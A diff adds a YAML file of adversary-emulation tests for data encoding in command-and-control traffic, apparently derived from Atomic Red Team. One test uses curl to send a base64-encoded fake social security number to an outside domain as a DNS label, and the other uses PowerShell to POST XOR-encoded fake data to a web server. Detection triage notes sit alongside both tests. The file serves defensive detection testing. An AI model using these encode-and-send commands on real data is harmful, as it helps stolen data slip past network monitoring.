@@ -1,0 +1,122 @@
+attack_technique: T1132.001
+display_name: 'Data Encoding: Standard Encoding'
+tactics:
+  - command-and-control
+description: Adversaries encode command-and-control data with standard schemes (base64, hex, XOR, gzip) so it passes
+  through filters and is harder to read.
+defenses:
+  - Network inspection that decodes common encodings in host names, URLs and bodies.
+  - Alerting on encoded DNS labels.
+tests:
+  - id: 8781899d-2987-4ade-aca0-bdb11b962cae
+    name: Data base64-encoded and sent as a host name label
+    description: Base64-encodes a fake social security number and sends a request to <encoded>.redcanary.com, putting
+      the encoded data in the DNS name.
+    source:
+      type: art
+      art_guid: 1164f70f-9a88-4dff-b9ff-dc70e7bf0c25
+      art_name: Base64 Encoded data.
+      changes: Uses printf (echo -n prints -n under macOS's sh); success checks the encoding matches base64_data and
+        that curl sent the request (a failed lookup of the encoded name is expected and still produces the DNS query).
+    platforms:
+      - macos
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      destination_url:
+        description: Domain the encoded label is put under.
+        type: string
+        default: redcanary.com
+      base64_data:
+        description: Expected encoding.
+        type: string
+        default: MTExLTExLTExMTE=
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1 && command -v base64 >/dev/null 2>&1
+        shell: sh
+        description: curl and base64 are installed
+    execute:
+      shell: sh
+      command: |
+        enc=$(printf "%s" "111-11-1111" | base64)
+        echo "encoded: $enc"
+        [ "$enc" = "#{base64_data}" ] || exit 1
+        curl -s -o /dev/null -m 10 -XPOST "#{base64_data}.#{destination_url}"
+        echo "curl exit code $? (6 means the encoded name did not resolve, as expected)"
+    success_criteria: 'The data encodes to #{base64_data} and curl sends the request.'
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Outbound requests whose host names or bodies carry base64, hex or XOR-encoded data (long random-looking
+        labels, = padding in DNS names, binary POST bodies from scripts).
+      false_positives: CDNs and telemetry use long random host labels; = in a DNS label and XORed POST bodies from
+        PowerShell are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1132/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1132.001/T1132.001.yaml
+
+  - id: de782481-ca54-40a6-8edb-2ec79709df6b
+    name: Data XOR-encoded and posted to a web server
+    description: XORs a fake directory listing with a key and posts the result to a web server with PowerShell.
+    source:
+      type: art
+      art_guid: c3ed6d2a-e3ad-400d-ad78-bbfdbfeacc08
+      art_name: XOR Encoded data.
+      changes: Converts the key's characters to bytes before XORing and posts the bytes (ART XORs bytes with characters,
+        which PowerShell may reject, and re-encodes the result as UTF-8 text); success checks the server answered
+        (any HTTP status).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      destination_url:
+        description: Web server to post to.
+        type: url
+        default: https://example.com
+      plaintext:
+        description: Data to encode.
+        type: string
+        default: Path\n----\nC:\Users\victim
+      key:
+        description: XOR key.
+        type: string
+        default: abcdefghijklmnopqrstuvwxyz123456
+    execute:
+      shell: powershell
+      command: |
+        $plaintext = [System.Text.Encoding]::UTF8.GetBytes("#{plaintext}")
+        $key = [System.Text.Encoding]::UTF8.GetBytes("#{key}")
+        $cyphertext = New-Object byte[] $plaintext.Length
+        for ($i = 0; $i -lt $plaintext.Length; $i++) { $cyphertext[$i] = $plaintext[$i] -bxor $key[$i % $key.Length] }
+        [System.Net.ServicePointManager]::Expect100Continue = $false
+        try { $r = Invoke-WebRequest -Uri "#{destination_url}" -Method POST -Body $cyphertext -DisableKeepAlive -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
+        catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } else { Write-Error "no answer: $($_.Exception.Message)"; exit 1 } }
+        Write-Output "posted $($cyphertext.Length) XOR-encoded bytes; server answered HTTP $code"
+        exit 0
+    success_criteria: The server answers the POST.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Outbound requests whose host names or bodies carry base64, hex or XOR-encoded data (long random-looking
+        labels, = padding in DNS names, binary POST bodies from scripts).
+      false_positives: CDNs and telemetry use long random host labels; = in a DNS label and XORed POST bodies from
+        PowerShell are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1132/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1132.001/T1132.001.yaml
